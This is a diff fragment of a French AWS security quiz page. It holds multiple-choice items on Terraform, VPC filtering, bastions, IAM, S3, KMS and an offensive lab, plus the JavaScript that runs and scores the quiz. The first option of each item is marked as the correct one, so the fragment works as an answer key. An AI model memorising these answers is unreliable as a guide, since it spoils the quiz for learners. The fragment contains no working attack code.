+{c:'iac',q:'TP : bucket créé à la main, main.tf ne déclare que aws_s3_object.repere. Que contient l\'état après apply ?',o:['Uniquement aws_s3_object.repere','Le bucket et l\'objet','Rien','Tous les objets du bucket'],e:'Le bucket n\'est référencé que par son nom (var.nom_bucket), pas déclaré comme ressource.'},
+{c:'iac',q:'Le tag Environment passe à « manuel » dans la console. Que propose le plan suivant ?',o:['Une mise à jour sur place vers « atelier »','Rien, Terraform ne voit pas les tags','Détruire et recréer l\'objet','Mettre la config à « manuel »'],e:'Dérive détectée : ~ "Environment" = "manuel" -> "atelier", 1 to change. La config fait foi.'},
+{c:'iac',q:'Avec for_each, on retire la clé « incident » de la map. Que se passe-t-il ?',o:['Seule fiches["incident"] est détruite','Toutes les fiches sont recréées','Rien ne change','Les index des fiches se décalent'],e:'Chaque instance a une adresse stable par sa clé ; avec count, les index se décaleraient.'},
+{c:'iac',q:'Après terraform destroy, que reste-t-il dans le bucket ?',o:['message.txt, envoyé à la main','repere-terraform.txt','Rien, tout est supprimé','Le state Terraform'],e:'Destroy ne touche que les ressources de l\'état (ici 3).'},
+{c:'iac',q:'Pourquoi la Version ID de repere-terraform.txt vaut-elle null ?',o:['Il a été créé avant l\'activation du versioning','Terraform désactive le versioning','L\'objet est chiffré','Le bucket est public'],e:'Les objets antérieurs au versioning ont la version null.'},
+{c:'iac',q:'Pourquoi exclure *.tfstate du dépôt Git ?',o:['L\'état peut contenir des valeurs sensibles','Il est trop gros','Git ne lit pas le JSON','Terraform le recrée à chaque plan'],e:'Même logique que les clés fuitées : rien de sensible dans un dépôt.'},
+{c:'iac',q:'Comment aws_s3_bucket_versioning cible-t-il un bucket créé à la main ?',o:['bucket = var.nom_bucket (par son nom)','Par une référence aws_s3_bucket.x.id','Par import automatique','Par son ARN dans le provider'],e:'Terraform gère les réglages sans gérer le bucket lui-même.'},
+{c:'iac',q:'Quel symbole du plan signifie une modification sur place ?',o:['~','+','-','-/+'],e:'+ création, - destruction, -/+ remplacement.'},
+{c:'iac',q:'Quel réglage était déjà actif avant l\'apply des protections ?',o:['Block Public Access, actif par défaut sur un nouveau bucket','Le versioning','Object Lock','SSE-KMS'],e:'Terraform l\'a seulement pris sous sa gestion ; le versioning, lui, a été activé.'}
+];
+/* Options rééquilibrées : longueurs proches, sans parenthèses ; o[0] reste la bonne réponse */
+{const NEWO={"0":["net",["La Network ACL","Le Security Group","Les deux filtres","Aucun des deux"]],"1":["net",["Les réponses reviennent sur un port éphémère","Pour autoriser les bases de données MySQL","Parce que SSH utilise ces ports en entrée","Pour permettre au ping de répondre"]],"2":["net",["Le SG est stateful et laisse passer le retour","Le SG autorise tout le trafic par défaut","Ces ports sont réservés et filtrés par AWS","Le SG ne filtre que le trafic en UDP"]],"4":["net",["Par numéro croissant, la première décide","Toutes les règles avant de décider","Les DENY d'abord, puis les ALLOW","Au hasard, selon la charge du subnet"]],"7":["net",["La NACL privée bloque l'ICMP entrant","Le NAT GW bloque tous les paquets ICMP","Le DNS ne répond pas depuis le subnet","La VM n'a aucune route par défaut"]],"8":["net",["L'Elastic IP du NAT Gateway","L'IP privée de la VM","L'IP publique du bastion","Rien, pas d'accès Internet"]],"10":["net",["0.0.0.0/0 vers l'IGW","0.0.0.0/0 vers le NAT GW","10.1.0.0/16 vers local","Aucune, c'est le SG"]],"11":["net",["reste allouée jusqu'au release","est libérée automatiquement","change d'adresse publique","est supprimée au bout de 24 h"]],"14":["net",["Regrouper les règles par rôle de serveur","Chiffrer le trafic entre les serveurs","Remplacer complètement les NACL","Réduire la facture mensuelle AWS"]],"16":["acc",["Une machine exposée mais durcie","Un pare-feu matériel d'AWS","Une base de données protégée","Un VPN managé pour les admins"]],"17":["acc",["Qui compromet le bastion a toutes les clés","Le bastion n'a pas de disque persistant","SSH interdit les clés sur un rebond","Les clés expirent sur le bastion"]],"18":["acc",["Sur le poste de l'admin","Sur le bastion","Sur le serveur cible","Dans AWS KMS"]],"19":["acc",["Elle relaie le TCP vers la cible via le bastion","Elle copie ta clé privée sur le bastion distant","Elle ouvre un tunnel VPN complet vers le VPC","Elle désactive l'authentification par clé SSH"]],"20":["acc",["Le chiffrement du disque","Le brute force","Le scan par des bots","Une faille SSH exploitée"]],"21":["acc",["Éviter exfiltration, C2 et malware","Accélérer le réseau sortant du VPC","Réduire le volume de logs générés","Parce qu'AWS l'impose sur chaque SG"]],"23":["acc",["Monitoring, forensics, analyse sécurité","Chiffrer l'ensemble du trafic du VPC","Bloquer les attaques SSH en temps réel","Remplacer complètement CloudTrail"]],"25":["off",["Le user_data de l'instance","La clé SSH vockey","Le mot de passe MySQL","La NACL du subnet privé"]],"27":["off",["Non, les clés API suffisaient","Oui, la clé du bastion","Oui, la clé de la DB","Oui, plus un accès console"]],"28":["off",["Stop, Start, ModifyInstanceAttribute","GetObject et PutObject sur S3","ListUsers et ListRoles sur IAM","Decrypt et GenerateDataKey sur KMS"]],"31":["off",["Il faut un PUT pour un jeton, puis l'en-tête","Il chiffre les métadonnées avec une clé KMS","Il déplace le service sur une autre adresse","Il exige le MFA pour chaque requête lancée"]],"33":["off",["Le shell doit sortir vers l'attaquant","Le user_data ne s'exécute plus","La NACL supprime le script","L'instance ne démarre plus du tout"]],"34":["off",["Clé longue durée aux droits EC2 trop larges","Une NACL du subnet privé mal configurée","L'absence de chiffrement des volumes EBS","Un bucket S3 laissé en accès public total"]],"36":["iam",["Qui fait la demande, puis ce qu'il peut faire","C'est exactement la même chose dans IAM","Ce qu'il peut faire, puis qui il est vraiment","Le mot de passe, puis la politique IAM"]],"38":["iam",["Il donne des identifiants temporaires STS","Il est lié à une seule personne physique","Il a un mot de passe permanent à lui","Il est interdit aux services AWS"]],"39":["iam",["Politiques sur les groupes, users dedans","Politiques inline sur chaque utilisateur","AdministratorAccess, puis restreindre","Tout faire avec le root user"]],"40":["iam",["Access key ID et secret access key","Login et mot de passe de la console","Une paire de clés SSH dédiée","Un certificat émis par ACM"]],"41":["iam",["Refusé","Autorisé","Selon l'ordre","Autorisé avec MFA"]],"42":["iam",["Elle est refusée, deny implicite","Elle est autorisée par défaut","Elle demande une confirmation","Elle est journalisée puis autorisée"]],"44":["iam",["Pour un lien 1:1 strict avec une entité","Pour la réutiliser sur plusieurs groupes","Pour profiter du versioning et du rollback","Pour définir une SCP sur un compte"]],"45":["iam",["Non, la boundary plafonne ses droits","Oui, la politique l'autorise bien","Oui, si le MFA est activé","Seulement en passant par la CLI"]],"46":["iam",["Interdit tout, sauf les ressources listées","Interdit seulement les ressources listées","Autorise tout sur les ressources listées","N'a aucun effet sur les permissions"]],"47":["iam",["Les Service Control Policies","Les bucket policies de S3","Les Network ACL du VPC","Les key policies de KMS"]],"49":["iam",["AWS Directory Service","Amazon Cognito","AWS IAM Identity Center","Amazon Macie"]],"50":["iam",["IP source, user agent, SSL, heure","Nom du bucket et clé de l'objet","Politiques attachées à l'identité","Région et zone de disponibilité"]],"52":["iam",["Il a CreateBucket mais pas PutObject","Le bucket est chiffré avec KMS","Le Block Public Access l'interdit","Il n'a pas activé le MFA"]],"53":["iam",["Les droits du rôle remplacent les siens","Le rôle est cassé ou mal configuré","IAM est temporairement indisponible","devuser a été retiré de son groupe"]],"54":["iam",["La bucket policy de bucket2 cite ce rôle","Le bucket2 est en accès public","Le rôle a AdministratorAccess","S3 ignore les politiques à l'upload"]],"55":["iam",["Sa relation d'approbation, la trust policy","Sa permissions policy qui est attachée","Le groupe de l'utilisateur seulement","La région où le rôle a été créé"]],"58":["data",["privées, accès avec identifiants AWS","publiques en lecture pour tout le monde","chiffrées avec SSE-C par défaut","ouvertes à tout le compte AWS"]],"61":["data",["on peut seulement le suspendre","on peut le désactiver à tout moment","il purge les versions après 30 jours","il chiffre automatiquement les objets"]],"62":["data",["Un bucket versionné","Un bucket public","Le chiffrement SSE-C","Une NACL dédiée"]],"63":["data",["personne, même root, ne peut supprimer","une permission spéciale permet de contourner","l'objet est supprimé à l'échéance","seul AWS peut encore le modifier"]],"64":["data",["L'appli chiffre avant l'envoi","AWS chiffre après réception","S3 chiffre avec ses clés","KMS chiffre en transit"]],"65":["data",["tu fournis la clé, S3 ne la garde pas","AWS gère entièrement les clés pour toi","la clé est stockée dans AWS KMS","la clé est dans Secrets Manager"]],"67":["data",["Des modules matériels HSM","Des tags sur les clés","Des Network ACL","Le versioning S3"]],"69":["data",["Oui","Non","Métadonnées seulement","Non, l'identité l'interdit"]],"71":["data",["Garder l'auth par mot de passe","Interdire le login root par SSH","Une paire de clés par utilisateur","Utiliser des tunnels SSH chiffrés"]],"72":["data",["Un certificat X.509 de confiance","Désactiver complètement TLS","Ouvrir le port 3389 à tous","Le même mot de passe partout"]],"73":["data",["Le renouvellement automatique","La détection des PII","La rotation des mots de passe","Le chiffrement des volumes EBS"]],"74":["data",["Bucket, clé et date d'expiration","Région, AZ et VPC cible","IP source, port et protocole","Utilisateur, groupe et rôle"]],"75":["data",["Avec une fonction Lambda","Avec une Network ACL","Uniquement à la main","Avec Amazon Macie"]],"78":["data",["Le chiffrement par défaut du bucket","Le Block Public Access du bucket","L'Object Lock en mode Compliance","Un VPC endpoint vers S3"]],"79":["kms",["InvalidArgument : SigV4 exigée","Le fichier affiché en clair","Le fichier chiffré, illisible","Une erreur 404 Not Found"]],"82":["kms",["Snapshot, volume chiffré, puis échange","Cocher « chiffrer » sur le volume actif","Activer SSE-S3 sur le volume EBS","Redémarrer l'instance avec IMDSv2"]],"83":["kms",["L'instance ne démarre plus","Rien, le volume reste lisible","Le volume est supprimé","La clé est recréée seule"]],"84":["kms",["KMS.DisabledException","AccessDenied lié aux ACL","Le fichier en clair","InvalidArgument SigV4"]],"86":["kms",["Avec le volume, à côté des données","Dans un bucket S3 public","Sur le poste de l'admin","Dans le user_data de l'instance"]],"87":["iac",["Des serveurs jetables et remplaçables","Un nom unique pour chaque serveur","Des serveurs allumés en permanence","Une config manuelle par serveur"]],"88":["iac",["Il montre les changements sans appliquer","Il applique tous les changements prévus","Il télécharge les providers nécessaires","Il supprime toute l'infrastructure"]],"89":["iac",["HCL, ou JSON","YAML uniquement","Python","Bash"]],"90":["iac",["Uniquement aws_s3_object.repere","Le bucket et l'objet repère","Rien du tout, état vide","Tous les objets du bucket"]],"91":["iac",["Une mise à jour sur place vers atelier","Rien, les tags sont ignorés par Terraform","Détruire puis recréer l'objet","Mettre la config à jour en manuel"]],"92":["iac",["Seule fiches[\"incident\"] est détruite","Toutes les fiches sont recréées","Rien ne change dans le fichier d'état","Les index des fiches se décalent"]],"93":["iac",["message.txt, envoyé à la main","repere-terraform.txt","Rien, tout est supprimé","Le fichier d'état Terraform"]],"94":["iac",["Créé avant l'activation du versioning","Terraform désactive le versioning","L'objet est chiffré avec KMS","Le bucket est public"]],"95":["iac",["L'état peut contenir des secrets","Le fichier est beaucoup trop gros","Git ne sait pas lire le JSON","Il est recréé à chaque plan"]],"96":["iac",["bucket = var.nom_bucket","Une référence aws_s3_bucket.x.id","Un import automatique","Son ARN dans le provider"]],"98":["iac",["Block Public Access, déjà actif","Le versioning du bucket S3","Object Lock activé sur le bucket","Le chiffrement SSE-KMS imposé"]]};for(const k in NEWO){const q=Q[k];if(q&&q.c===NEWO[k][0])q.o=NEWO[k][1];}}
+const $=s=>document.querySelector(s);
+const esc=s=>String(s).replace(/[&<>"']/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+const shuf=a=>{a=a.slice();for(let i=a.length-1;i>0;i--){const j=Math.floor(Math.random()*(i+1));[a[i],a[j]]=[a[j],a[i]]}return a};
+let sel=new Set(Object.keys(CH)),run=null;
+$('#nq').textContent=Q.length;
+const getBest=()=>{try{return localStorage.getItem('awsSecuBest')}catch(e){return null}};
+const setBest=v=>{try{localStorage.setItem('awsSecuBest',v)}catch(e){}};
+const showBest=()=>{const b=getBest();$('#best').textContent=b?b+' %':'–'};showBest();
+const chips=()=>{$('#chips').innerHTML='<button class="chip" type="button" data-k="all" aria-pressed="'+(sel.size===Object.keys(CH).length)+'">Tous</button>'+Object.entries(CH).map(([k,v])=>'<button class="chip" type="button" data-k="'+k+'" aria-pressed="'+sel.has(k)+'">'+esc(v)+' ('+Q.filter(q=>q.c===k).length+')</button>').join('')};
+chips();
+$('#chips').addEventListener('click',ev=>{const b=ev.target.closest('.chip');if(!b)return;const k=b.dataset.k;
+ if(k==='all')sel=new Set(Object.keys(CH));else if(sel.size===Object.keys(CH).length)sel=new Set([k]);else{sel.has(k)?sel.delete(k):sel.add(k);if(!sel.size)sel=new Set(Object.keys(CH))}chips()});
+const start=list=>{run={qs:list.map(q=>({...q,opts:shuf(q.o.map((t,i)=>({t,ok:i===0})))})),i:0,ans:[]};draw()};
+$('#start').addEventListener('click',()=>{const pool=shuf(Q.filter(q=>sel.has(q.c)));start(pool.slice(0,+$('#cnt').value))});
+const draw=()=>{const r=run,q=r.qs[r.i],a=r.ans[r.i];const L='ABCD';
+ $('#zone').innerHTML='<div class="card"><div class="bar"><i style="width:'+(r.i/r.qs.length*100)+'%"></i></div><div class="meta"><span>Question '+(r.i+1)+' / '+r.qs.length+'</span><span>'+esc(CH[q.c])+' · '+r.ans.filter(x=>x&&x.ok).length+' juste(s)</span></div><p class="qt">'+esc(q.q)+'</p><div class="opts">'+
+ q.opts.map((o,j)=>{let c='';if(a){if(o.ok)c=' ok';else if(a.j===j)c=' ko'}return '<button class="opt'+c+'" type="button" data-j="'+j+'"'+(a?' disabled':'')+'><span class="l">'+L[j]+'</span><span>'+esc(o.t)+'</span></button>'}).join('')+'</div>'+
+ (a?'<div class="exp'+(a.ok?'':' bad')+'"><b>'+(a.ok?'Bonne réponse.':'Raté.')+'</b> '+esc(q.e)+'</div><div class="nx"><button class="go" id="next" type="button">'+(r.i+1<r.qs.length?'Question suivante':'Voir le résultat')+'</button></div>':'')+'</div>';
+ const n=$('#next');if(n)n.focus()};
+$('#zone').addEventListener('click',ev=>{if(!run)return;
+ const o=ev.target.closest('.opt');if(o&&!o.disabled){const j=+o.dataset.j;run.ans[run.i]={j,ok:run.qs[run.i].opts[j].ok};draw();return}
+ if(ev.target.id==='next'){run.i++;run.i<run.qs.length?draw():end();$('#qcm').scrollIntoView({block:'start'});return}
+ if(ev.target.id==='again'){start(run.qs.map(({opts,...q})=>q));return}
+ if(ev.target.id==='errs'){const w=run.qs.filter((q,i)=>!run.ans[i].ok).map(({opts,...q})=>q);if(w.length)start(w)}});
+document.addEventListener('keydown',ev=>{if(!run||!$('#zone .card')||/INPUT|SELECT|TEXTAREA/.test(document.activeElement.tagName))return;const k=ev.key.toUpperCase();const j='ABCD'.indexOf(k)>-1?'ABCD'.indexOf(k):'1234'.indexOf(k);if(j>-1&&!run.ans[run.i]){const b=document.querySelector('.opt[data-j="'+j+'"]');if(b)b.click()}});
+const end=()=>{const r=run,n=r.qs.length,ok=r.ans.filter(a=>a.ok).length,pct=Math.round(ok/n*100);
+ const b=getBest();if(n>=10&&(!b||pct>+b)){setBest(pct);showBest()}
+ const by=Object.keys(CH).map(k=>{const idx=r.qs.map((q,i)=>q.c===k?i:-1).filter(i=>i>-1);return {k,t:idx.length,g:idx.filter(i=>r.ans[i].ok).length}}).filter(x=>x.t);
+ const wrong=r.qs.map((q,i)=>({q,a:r.ans[i]})).filter(x=>!x.a.ok);
+ $('#zone').innerHTML='<div class="card"><div class="meta"><span>Résultat</span><span>'+ok+' / '+n+'</span></div><div class="score">'+pct+' %</div><p>'+(pct>=80?'Solide. Refais une partie sur tes chapitres les plus faibles.':pct>=50?'En bonne voie : relis les chapitres sous 70 % puis rejoue tes erreurs.':'Relis les fiches des chapitres en rouge avant de rejouer.')+'</p><div class="rows">'+
+ by.map(x=>'<div class="row"><span>'+esc(CH[x.k])+'</span><span class="t"><i style="width:'+(x.g/x.t*100)+'%"></i></span><span>'+x.g+' / '+x.t+'</span></div>').join('')+'</div><div class="nx">'+(wrong.length?'<button class="go" id="errs" type="button">Rejouer mes '+wrong.length+' erreur(s)</button>':'')+'<button class="go alt" id="again" type="button">Recommencer cette série</button></div>'+
+ (wrong.length?'<h3>À revoir</h3>'+wrong.map(x=>'<div class="rv"><p><b>'+esc(x.q.q)+'</b></p><p>Ta réponse : '+esc(x.q.opts[x.a.j].t)+'</p><p>Bonne réponse : <b>'+esc(x.q.o[0])+'</b></p><p style="color:var(--mut)">'+esc(x.q.e)+'</p></div>').join(''):'')+'</div>'};
+}
+</script>
+</body>
+</html>
